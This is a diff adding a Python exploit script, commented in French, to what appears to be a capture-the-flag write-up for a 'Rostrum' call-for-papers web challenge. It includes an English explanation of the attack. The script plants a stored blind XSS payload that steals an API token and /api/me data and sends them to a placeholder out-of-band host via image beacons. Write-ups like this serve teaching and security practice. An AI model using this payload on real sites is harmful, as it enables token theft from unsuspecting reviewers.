@@ -68,6 +68,59 @@ Once URL-decoded (`%7B` to `{`, `%7D` to `}`), we get the flag.
 python exploit.py https://<instance>.mystery-challenges.webverselabs-pro.com https://<my-oob-host>
 ```
 
+{% raw %}
+```python
+#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+"""
+Exploit A-Z - Challenge "Rostrum" (Hack The Holiday's 2026, HARD, 350 pts)
+--------------------------------------------------------------------------
+Bureau d'appel a communications (call-for-papers). Un speaker soumet une
+proposition de talk ; le COMITE de programme (un bot) la relit dans son espace.
+La CSP autorise les gestionnaires d'evenements inline (onerror) mais bloque
+<script> et 'unsafe-eval'. img-src * -> exfiltration possible par image beacon.
+=> XSS stocke en aveugle via l'abstract : <img onerror=...> lit /api/me
+(rostrum.apiToken = le flag) + localStorage et l'envoie a un collaborateur
+hors-bande (Interact). Le flag arrive dans l'historique HTTP du collaborateur.
+
+Usage : python exploit.py https://<instance>...  https://<oob-host>
+"""
+import sys, requests
+
+BASE = sys.argv[1].rstrip("/") if len(sys.argv) > 1 else "http://localhost"
+OOB  = sys.argv[2].rstrip("/") if len(sys.argv) > 2 else "https://YOUR-OOB-HOST"
+
+# Code inline (pas d'eval : la CSP interdit 'unsafe-eval'). Beacon image vers l'OOB.
+JS = (
+    "var t=(localStorage.getItem('rostrum.apiToken')||'');"
+    "new Image().src='" + OOB + "/ls?d=rostrum.apiToken='+encodeURIComponent(t);"
+    "fetch('/api/me').then(r=>r.text()).then(function(d){"
+    "new Image().src='" + OOB + "/me?d='+encodeURIComponent(d);});"
+)
+ABSTRACT = '<img src=x onerror="' + JS + '">'
+
+def main():
+    s = requests.Session()
+    # Soumission d'une proposition de talk ; l'abstract porte le payload XSS.
+    data = {
+        "title": "Zero-downtime migrations",
+        "speaker": "Alex Researcher",
+        "email": "alex@example.com",
+        "track": "Platform and Infrastructure",
+        "abstract": ABSTRACT,
+        "bio": "Speaker",
+    }
+    r = s.post(BASE + "/submit", data=data, allow_redirects=True, timeout=20)
+    print("[*] soumission :", r.status_code, "len", len(r.text))
+    print("[*] Le comite (bot) va relire la proposition et declencher le onerror.")
+    print("[*] Surveille l'historique HTTP de ton collaborateur OOB :")
+    print("    GET " + OOB + "/ls?d=rostrum.apiToken=WEBVERSE{...}   <= le flag")
+
+if __name__ == "__main__":
+    main()
+```
+{% endraw %}
+
 ### Analysis
 
 **The attack path, end to end.** We submit a talk proposal whose abstract field contains an `<img onerror=...>` XSS payload. The text is stored and reflected without sanitization in the area where the committee reviews proposals. Because the CSP forbids `<script>` but allows inline handlers, the `onerror` runs in the committee's browser; there it reads the `rostrum.apiToken` secret from localStorage and exfiltrates it via an image beacon (`img-src *`) to our out-of-band collaborator. The flag shows up in that collaborator's HTTP log.
